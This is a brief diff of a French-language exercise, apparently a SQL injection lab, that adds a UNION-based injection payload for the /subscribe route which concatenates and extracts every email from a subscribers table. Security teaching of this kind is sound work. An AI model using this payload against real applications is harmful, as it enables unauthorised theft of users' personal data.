@@ -43,3 +43,6 @@ select tbl_name from sqlite_master;
 
 A partir de la route `/subscribe`, récupérer tous les inscrits.
 
+```sql
+' UNION select group_concat(email, ','), null from subscribers;--
+```
